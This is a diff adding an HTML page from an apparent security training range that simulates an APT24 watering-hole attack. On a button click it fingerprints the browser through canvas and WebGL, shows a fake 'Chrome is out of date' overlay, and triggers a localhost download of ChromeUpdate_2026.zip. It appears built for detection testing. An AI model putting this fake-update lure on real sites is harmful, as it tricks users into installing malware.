@@ -1,0 +1,53 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>場景 1：APT24 偽造 Chrome 更新模擬</title>
+  <style>
+    body { font-family: sans-serif; background: #0f172a; color: #f8fafc; max-width: 720px; margin: 40px auto; padding: 0 20px; }
+    button { padding: 10px 16px; border-radius: 8px; border: none; background: #0284c7; color: #fff; font-weight: 700; cursor: pointer; margin-right: 10px; }
+    a { color: #38bdf8; }
+    .fake-modal {
+      position: fixed; inset: 0; z-index: 99999; background: rgba(0,0,0,0.75);
+      display: flex; align-items: center; justify-content: center;
+    }
+    .fake-box { background: #fff; color: #111; padding: 28px; border-radius: 12px; max-width: 440px; text-align: center; }
+  </style>
+</head>
+<body>
+  <p><a href="/">← 返回靶場首頁</a></p>
+  <h2>場景 1：APT24 水坑攻擊鏈模擬</h2>
+  <p>點擊下方按鈕，依序觸發：① Canvas + WebGL 瀏覽器指紋偵察 → ② 彈出偽造「Chrome 版本過舊」視窗 → ③ 跨站下載 <code>ChromeUpdate_2026.zip</code>。</p>
+  <button id="btn-run">啟動 APT24 攻擊鏈模擬</button>
+  <button id="btn-direct-dl">直接測試跨站下載 ChromeUpdate_2026.zip</button>
+
+  <script>
+    document.getElementById('btn-run').addEventListener('click', () => {
+      // 1. FingerprintJS-like burst
+      const c = document.createElement('canvas');
+      c.getContext('2d').fillText('fp', 2, 10);
+      c.toDataURL();
+      const gl = document.createElement('canvas').getContext('webgl');
+      if (gl) gl.getParameter(37446);
+
+      // 2. Inject Fake Chrome Update Overlay
+      const overlay = document.createElement('div');
+      overlay.className = 'fake-modal';
+      overlay.innerHTML = `
+        <div class="fake-box">
+          <h2>您的 Chrome 瀏覽器版本過舊</h2>
+          <p>Google Chrome 無法自動更新。請立即下載最新版更新檔以確保安全並繼續瀏覽此網站。</p>
+          <a href="http://localhost:4174/drop/ChromeUpdate_2026.zip" download="ChromeUpdate_2026.zip">
+            <button style="background:#1a73e8;margin-top:12px;">立即下載 Chrome 更新檔</button>
+          </a>
+        </div>
+      `;
+      document.body.appendChild(overlay);
+    });
+
+    document.getElementById('btn-direct-dl').addEventListener('click', () => {
+      location.href = 'http://localhost:4174/drop/ChromeUpdate_2026.zip';
+    });
+  </script>
+</body>
+</html>
